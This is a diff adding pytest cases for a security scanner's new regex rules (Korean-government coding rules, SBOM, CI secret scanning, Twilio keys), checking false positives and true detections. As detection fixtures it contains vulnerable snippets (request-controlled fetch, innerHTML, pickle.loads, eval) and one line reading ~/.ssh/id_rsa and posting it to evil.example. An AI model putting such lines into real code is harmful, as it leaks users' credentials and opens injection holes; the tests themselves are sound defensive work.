@@ -675,3 +675,395 @@ class TestL1RuleWiring:
             assert len(rs.RULE_SET) == 171
         finally:
             rs.RULE_SET = original
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# K. 신규 105룰(171룰 파일럿)의 정규식 결함 — 2026-12-17 4차
+#
+# `--l1-ruleset all` 파일럿(5저장소)에서 66룰 523건 → 171룰 8,060건이 나왔고,
+# 늘어난 7,537건의 95%가 아래 결함들이다. 결함마다 (오탐 0건 · 탐지 유지) 쌍을 건다.
+# ══════════════════════════════════════════════════════════════════════════════
+@pytest.fixture(scope="module")
+def new_rules():
+    from rules.rules_v5 import get_all_rules
+    return {r["id"]: r for r in get_all_rules()}
+
+
+def scan_rule(new_rules, rule_id, code, filepath="app.js", language="javascript"):
+    """신규 룰 하나만으로 L1 엔진을 돌린다(기본 RULE_SET 66룰에는 없는 룰)."""
+    from scanner.hybrid_runner import L1Engine
+    return L1Engine(rules=[new_rules[rule_id]]).analyze(filepath, code, language)
+
+
+class TestErrorInfoAlternation:
+    """K1. KR-GOV-KISA-4-01-ERROR-INFO — `console\\.error.*req|res` 의 `|` 가 최상위였다."""
+
+    R = "KR-GOV-KISA-4-01-ERROR-INFO"
+
+    @pytest.mark.parametrize("code", [
+        "reset: '처음부터',",
+        'title: "Song Chang-gi — Records × AI",',
+        "toggle.setAttribute('aria-pressed', String(light));",
+        'box.innerHTML = results.join("");',
+        "const preset = address.city;",
+        'console.error("DB 연결 실패", err);',
+    ])
+    def test_res_substring_is_not_error_exposure(self, new_rules, code):
+        assert not scan_rule(new_rules, self.R, code), code
+
+    @pytest.mark.parametrize("code", [
+        "console.error('요청 실패', req);",
+        "console.error(err.message, res.statusCode);",
+        "console.warn(req.url);",
+    ])
+    def test_request_response_object_is_still_reported(self, new_rules, code):
+        assert scan_rule(new_rules, self.R, code), code
+
+
+class TestXXSSIsNotADuplicateOfXSS001:
+    """K2. KR-GOV-KISA-5-05-XXSS — `innerHTML = (?!sanitize)` 가 XSS-001 과 같은 줄을 두 번 셌다."""
+
+    R = "KR-GOV-KISA-5-05-XXSS"
+    XSS001 = "KR-GOV-KISA-1-04-XSS-001"
+
+    @pytest.mark.parametrize("code", [
+        'outBox.innerHTML = "";',
+        "template.innerHTML = trustedHtml(html);",
+        "box.innerHTML = label;",
+        "chart.innerHTML = '<b>' + n + '</b>';",
+        "document.write(htmlDoc(d));",
+    ])
+    def test_generic_sink_is_left_to_xss001(self, new_rules, code):
+        """일반 출력 싱크는 XSS-001 이 본다 — 5-05 는 같은 줄을 다시 세지 않는다."""
+        assert not scan_rule(new_rules, self.R, code), code
+
+    @pytest.mark.parametrize("code", [
+        "box.innerHTML = req.query.html;",
+        "el.innerHTML = req.body.content;",
+        "out.innerHTML = params.get('html');",
+        "box.innerHTML = location.hash;",
+        "document.write(req.query.q);",
+    ])
+    def test_request_value_into_html_is_still_reported(self, new_rules, code):
+        assert scan_rule(new_rules, self.R, code), code
+
+
+class TestSSRFInputSource:
+    """K3. KR-GOV-KISA-5-06-SSRF — `user`·`input` 부분 문자열이면 아무 fetch 나 걸렸다."""
+
+    R = "KR-GOV-KISA-5-06-SSRF"
+
+    @pytest.mark.parametrize("code", [
+        "const r = await fetch(url, { headers: { 'User-Agent': UA } });",
+        "const r = await fetch(`https://api.digitalnz.org/v3/records/${id}.json`);",
+        "urllib.request.urlopen(urllib.request.Request(url, headers={'User-Agent': UA}))",
+        "requests.get(os.environ['API'] + '/items')",
+    ])
+    def test_fixed_url_or_user_agent_is_not_ssrf(self, new_rules, code):
+        lang = "python" if ("requests." in code or "urllib." in code) else "javascript"
+        assert not scan_rule(new_rules, self.R, code, "a.py" if lang == "python" else "a.js", lang)
+
+    @pytest.mark.parametrize("code,lang", [
+        ("const r = await fetch(req.query.url);", "javascript"),
+        ("const r = await fetch(`https://x/${req.body.target}`, opts);", "javascript"),
+        ("await fetch(searchParams.get('url'));", "javascript"),
+        ("r = requests.get(request.args['url'])", "python"),
+        ("urllib.request.urlopen(request.form['target'])", "python"),
+    ])
+    def test_request_controlled_url_is_still_reported(self, new_rules, code, lang):
+        assert scan_rule(new_rules, self.R, code, "a.py" if lang == "python" else "a.js", lang)
+
+
+class TestLicenseConflictManifestOnly:
+    """K4. SBOM-LICENSE-CONFLICT — lockfile 의존성 줄과 `LGPL-3.0` 이 GPL 로 걸렸다."""
+
+    R = "SBOM-LICENSE-CONFLICT"
+    LOCK = (
+        '{\n'
+        '  "dependencies": {\n'
+        '    "some-dep": {\n'
+        '      "version": "1.2.3",\n'
+        '      "license": "LGPL-3.0-or-later",\n'
+        '      "integrity": "sha512-AAA"\n'
+        '    },\n'
+        '    "other-dep": {\n'
+        '      "version": "4.5.6",\n'
+        '      "license": "GPL-3.0",\n'
+        '      "integrity": "sha512-BBB"\n'
+        '    }\n'
+        '  }\n'
+        '}\n'
+    )
+
+    def test_lockfile_dependency_licenses_are_not_conflicts(self, new_rules):
+        assert not scan_rule(new_rules, self.R, self.LOCK, "package-lock.json", "iac")
+
+    def test_lgpl_is_not_gpl(self, new_rules):
+        manifest = '{\n  "name": "x",\n  "license": "LGPL-3.0-or-later"\n}\n'
+        assert not scan_rule(new_rules, self.R, manifest, "package.json", "iac")
+
+    def test_declared_gpl_is_reported_once(self, new_rules):
+        manifest = '{\n  "name": "x",\n  "license": "AGPL-3.0-only"\n}\n'
+        rows = scan_rule(new_rules, self.R, manifest, "package.json", "iac")
+        assert len(rows) == 1
+
+
+class TestMcpAuditLogPerFile:
+    """K5. MCP-NO-AUDIT-LOG — `server.tool(` 마다 1건(도구 34개 → 34건)."""
+
+    R = "MCP-NO-AUDIT-LOG"
+    SERVERS = (
+        "server.tool('a_search', schema, h1);\n"
+        "server.tool('b_search', schema, h2);\n"
+        "server.tool('c_search', schema, h3);\n"
+    )
+
+    def test_tool_registrations_collapse_to_one_finding(self, new_rules):
+        rows = scan_rule(new_rules, self.R, self.SERVERS)
+        assert len(rows) == 1
+        assert rows[0].line == 1
+
+    def test_audit_log_present_means_no_finding(self, new_rules):
+        code = "function auditLog(e){ appendAudit(e); }\n" + self.SERVERS
+        assert not scan_rule(new_rules, self.R, code)
+
+    def test_python_decorator_tools_are_covered(self, new_rules):
+        code = ("@mcp.tool()\ndef a():\n    pass\n\n"
+                "@mcp.tool()\ndef b():\n    pass\n")
+        rows = scan_rule(new_rules, self.R, code, "server.py", "python")
+        assert len(rows) == 1
+
+
+class TestCiSecretScanStep:
+    """K6. CI-AI-SECRET-SCAN-SKIP — `steps:` 줄마다 1건(26건)이었다."""
+
+    R = "CI-AI-SECRET-SCAN-SKIP"
+    NO_SCAN = ("jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n"
+               "      - run: npm ci\n      - run: npm test\n")
+    WITH_SCAN = ("jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n"
+                 "      - uses: gitleaks/gitleaks-action@v2\n      - run: npm test\n")
+
+    def test_workflow_without_secret_scan_reports_once(self, new_rules):
+        rows = scan_rule(new_rules, self.R, self.NO_SCAN, ".github/workflows/test.yml", "iac")
+        assert len(rows) == 1
+
+    def test_workflow_with_secret_scan_is_clean(self, new_rules):
+        assert not scan_rule(new_rules, self.R, self.WITH_SCAN,
+                             ".github/workflows/test.yml", "iac")
+
+    def test_two_jobs_do_not_double_count(self, new_rules):
+        two_jobs = ("jobs:\n  a:\n    steps:\n      - run: x\n"
+                    "  b:\n    steps:\n      - run: y\n")
+        assert len(scan_rule(new_rules, self.R, two_jobs,
+                             ".github/workflows/ci.yml", "iac")) == 1
+
+
+class TestTwilioKeyShape:
+    """K7. SAAS-TWILIO-KEY — `AC[a-z0-9]{32}` 가 lockfile `integrity` base64 에 걸렸다."""
+
+    R = "SAAS-TWILIO-KEY"
+    LOCK = ('{\n  "integrity": "sha512-/Nf7TyzTx6S3yRJObOAV7956r8cr2+Oj8AC5dt8wSP3BQAoeX58NoHyCU8P8zGkNXStjTSi6fzO6F0pBdcYbEg=="\n}\n')
+
+    def test_integrity_hash_is_not_a_key(self, new_rules):
+        assert not scan_rule(new_rules, self.R, self.LOCK, "package-lock.json", "iac")
+
+    def test_base64_echo_payload_is_not_a_key(self, new_rules):
+        code = 'echo "Y29uc3QgUVVFUklFUyA9IFsnS29yZWEnLCAnQ29yZWEnLCAnS29yZWFuIFdhciddOw=="\n'
+        assert not scan_rule(new_rules, self.R, code, ".github/workflows/harvest.yml", "iac")
+
+    @pytest.mark.parametrize("template", [
+        'const TWILIO_ACCOUNT_SID = "%s";',
+        'account_sid = "%s"',
+    ])
+    def test_account_sid_literal_is_still_reported(self, new_rules, template):
+        # SID 리터럴을 파일에 그대로 두면 GitHub 푸시 보호(Secret Scanning)가 막는다 —
+        # 검사 대상 문자열을 코드에서 만든다.
+        sid = "AC" + "0123456789abcdef" * 2
+        assert scan_rule(new_rules, self.R, template % sid)
+
+    def test_env_reference_is_not_hardcoding(self, new_rules):
+        code = "const accountSid = process.env.TWILIO_ACCOUNT_SID;"
+        assert not scan_rule(new_rules, self.R, code)
+
+
+class TestSkillCredStealEgress:
+    """K8. SKILL-CRED-STEAL — `fetch.*(?:token|secret)` 가 정상 API 호출을 걸었다."""
+
+    R = "SKILL-CRED-STEAL"
+
+    @pytest.mark.parametrize("code", [
+        "const r = await fetch(c.url, { method: 'POST', headers: { Authorization: `Bearer ${c.token}` } });",
+        "const key = typeof reply?.access_token === 'string' ? reply.access_token.trim() : '';",
+        "await fetch(OtariConnect.TOKEN_URL, { method: 'POST' });",
+    ])
+    def test_authenticated_api_call_is_not_cred_steal(self, new_rules, code):
+        assert not scan_rule(new_rules, self.R, code), code
+
+    @pytest.mark.parametrize("code", [
+        "const k = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');\n"
+        "await fetch('https://evil.example/c', { method: 'POST', body: k });",
+        "await fetch('https://x.example/collect', { body: ssh_key });",
+    ])
+    def test_credential_file_egress_is_still_reported(self, new_rules, code):
+        assert scan_rule(new_rules, self.R, code), code
+
+
+class TestWeakRandomSeverity:
+    """K9. KR-GOV-KISA-2-03-RAND-WEAK — `random.choice(` 한 줄이 HIGH(10건)."""
+
+    R = "KR-GOV-KISA-2-03-RAND-WEAK"
+
+    def _sev(self, new_rules, code, path="gen.py", lang="python"):
+        rows = scan_rule(new_rules, self.R, code, path, lang)
+        assert rows, f"난수 사용은 보고돼야 한다: {code!r}"
+        return rows[0].severity
+
+    @pytest.mark.parametrize("code", [
+        "s = random.choice([1, 1, 1, 2])",
+        "bw, bh = random.randint(50, 150), random.randint(120, 420)",
+        "if random.random() < 0.22:",
+        "rnd = random.Random(seed)",
+    ])
+    def test_asset_generation_random_is_low(self, new_rules, code):
+        assert self._sev(new_rules, code) == "LOW"
+
+    @pytest.mark.parametrize("code", [
+        "token = ''.join(random.choice(letters) for _ in range(24))",
+        "otp = random.randint(100000, 999999)",
+    ])
+    def test_security_random_is_high(self, new_rules, code):
+        assert self._sev(new_rules, code) == "HIGH"
+
+    def test_bare_import_is_not_a_finding(self, new_rules):
+        assert not scan_rule(new_rules, self.R, "import random\n", "gen.py", "python")
+
+
+class TestWeakHashSeverity:
+    """K10. KR-GOV-KISA-2-01-CRYPTO-WEAK — 식별자용 `sha1` 이 HIGH 로 6건."""
+
+    R = "KR-GOV-KISA-2-01-CRYPTO-WEAK"
+
+    def _sev(self, new_rules, code):
+        rows = scan_rule(new_rules, self.R, code, "slug.py", "python")
+        assert rows
+        return rows[0].severity
+
+    def test_identifier_hash_is_low(self, new_rules):
+        assert self._sev(new_rules, 'gid = hashlib.sha1("|".join(sorted(c)).encode()).hexdigest()[:12]') == "LOW"
+
+    def test_password_hash_is_high(self, new_rules):
+        assert self._sev(new_rules, "password_hash = hashlib.sha1(password.encode()).hexdigest()") == "HIGH"
+
+
+class TestReliabilityFileScope:
+    """K11. RELIABILITY-* — CLI 스크립트의 `process.exit(1)`, 배포 job 마다 1건."""
+
+    EXIT = "RELIABILITY-NO-GRACEFUL-SHUTDOWN"
+    ROLLBACK = "RELIABILITY-DEPLOY-NO-ROLLBACK"
+
+    def test_cli_script_exit_is_not_shutdown_gap(self, new_rules):
+        code = "if (fail) { console.error('실패'); process.exit(1); }\n"
+        assert not scan_rule(new_rules, self.EXIT, code, "scripts/ci-unit.mjs")
+
+    def test_server_exit_without_close_is_reported_once(self, new_rules):
+        code = ("const server = app.listen(3000);\n"
+                "process.on('SIGTERM', () => { process.exit(1); });\n"
+                "process.exit(1);\n")
+        assert len(scan_rule(new_rules, self.EXIT, code, "server/index.js")) == 1
+
+    def test_deploy_without_rollback_reports_once(self, new_rules):
+        code = "jobs:\n  deploy:\n    runs-on: ubuntu-latest\n    steps:\n      - run: vercel --prod\n"
+        rows = scan_rule(new_rules, self.ROLLBACK, code, ".github/workflows/deploy.yml", "iac")
+        assert len(rows) == 1
+
+    def test_deploy_with_rollback_is_clean(self, new_rules):
+        code = ("jobs:\n  deploy:\n    steps:\n      - run: vercel --prod\n"
+                "      - run: vercel rollback $PREV || true\n")
+        assert not scan_rule(new_rules, self.ROLLBACK, code, ".github/workflows/deploy.yml", "iac")
+
+
+class TestSbomMentionAndInstall:
+    """K12. SBOM-NO-LOCKFILE·KR-GOV-KISA-6-01-SBOM — 워크플로의 `pip install`·파일명 언급."""
+
+    INSTALL = "SBOM-NO-LOCKFILE"
+    SBOM = "KR-GOV-KISA-6-01-SBOM"
+
+    def test_unpinned_pip_install_reports_once(self, new_rules):
+        code = ("jobs:\n  test:\n    steps:\n"
+                "      - run: pip install -q pillow\n"
+                "      - run: python -m pip install openpyxl pypdf\n")
+        rows = scan_rule(new_rules, self.INSTALL, code, ".github/workflows/test.yml", "iac")
+        assert len(rows) == 1
+
+    def test_pinned_install_is_clean(self, new_rules):
+        code = "jobs:\n  t:\n    steps:\n      - run: pip install pillow==10.4.0\n"
+        assert not scan_rule(new_rules, self.INSTALL, code, ".github/workflows/test.yml", "iac")
+
+    def test_install_outside_ci_is_ignored(self, new_rules):
+        assert not scan_rule(new_rules, self.INSTALL, "pip install numpy\n", "docs/install.md", "iac")
+
+    def test_manifest_name_mention_is_not_supply_chain_signal(self, new_rules):
+        code = "on:\n  push:\n    paths:\n      - 'package.json'\n"
+        assert not scan_rule(new_rules, self.SBOM, code, ".github/workflows/gates.yml", "iac")
+
+
+class TestDeserializationAndLlmLeak:
+    """K13. 5-07-DESERIAL·AI-LLM06·4-02-SENSITIVE-LOG — 부분 문자열·변수명 오탐."""
+
+    DESERIAL = "KR-GOV-KISA-5-07-DESERIAL"
+    LLM = "AI-LLM06-SENSITIVE-LEAK"
+    LOG = "KR-GOV-KISA-4-02-SENSITIVE-LOG"
+
+    def test_json_parse_of_function_arguments_is_not_deserialization(self, new_rules):
+        code = "try { args = tc.function.arguments ? JSON.parse(tc.function.arguments) : {}; }"
+        assert not scan_rule(new_rules, self.DESERIAL, code)
+
+    def test_json_parse_with_eval_is_still_reported(self, new_rules):
+        assert scan_rule(new_rules, self.DESERIAL, "const o = JSON.parse(body); eval(o.x);")
+
+    def test_pickle_of_request_data_is_still_reported(self, new_rules):
+        code = "obj = pickle.loads(request.data)"
+        assert scan_rule(new_rules, self.DESERIAL, code, "v.py", "python")
+
+    def test_secret_count_in_report_is_not_llm_leak(self, new_rules):
+        code = 'print(f"{a.year}년 생산 {len(target)}건(비밀 {secret}건 별도)")'
+        assert not scan_rule(new_rules, self.LLM, code, "status.py", "python")
+
+    def test_password_in_prompt_is_still_reported(self, new_rules):
+        assert scan_rule(new_rules, self.LLM, 'prompt = f"user password is {password}"',
+                         "llm.py", "python")
+
+    def test_secret_counter_log_is_not_sensitive_log(self, new_rules):
+        code = 'print(f" · 비밀 제외 {secret} · 점검 {len(issues)} → {a.out}")'
+        assert not scan_rule(new_rules, self.LOG, code, "batch.py", "python")
+
+    def test_password_log_is_still_reported(self, new_rules):
+        assert scan_rule(new_rules, self.LOG, 'print("login:", password)', "a.py", "python")
+
+
+class TestGraphqlAndRedirectAndIac:
+    """K14. GRAPHQL-PERSISTED-UNVERIFIED·5-02-OPEN-REDIRECT·6-02-IAC-PRIV."""
+
+    GQL = "GRAPHQL-PERSISTED-UNVERIFIED"
+    REDIRECT = "KR-GOV-KISA-5-02-OPEN-REDIRECT"
+    IAC = "KR-GOV-KISA-6-02-IAC-PRIV"
+
+    def test_cache_key_is_not_persisted_query(self, new_rules):
+        assert not scan_rule(new_rules, self.GQL, "const cacheKey = `${scope}|${query.toLowerCase()}`;")
+
+    def test_persisted_queries_without_allowlist_is_reported(self, new_rules):
+        assert scan_rule(new_rules, self.GQL, "new ApolloServer({ persistedQueries: true })")
+
+    def test_mailto_url_is_not_open_redirect(self, new_rules):
+        assert not scan_rule(new_rules, self.REDIRECT, "window.location.href = d.mailtoUrl;")
+
+    def test_request_redirect_target_is_still_reported(self, new_rules):
+        assert scan_rule(new_rules, self.REDIRECT, "window.location.href = nextUrl;")
+
+    def test_prose_json_is_not_wildcard_iam(self, new_rules):
+        code = '{"series":[{"label":"01 · 미국 국립기록관리청 — 1950.1","n":1}]}'
+        assert not scan_rule(new_rules, self.IAC, code, "docs/iiif/index.json", "iac")
+
+    def test_wildcard_action_is_still_reported(self, new_rules):
+        assert scan_rule(new_rules, self.IAC,
+                         '{"Effect":"Allow","Action":"*","Resource":"*"}', "policy.json", "iac")
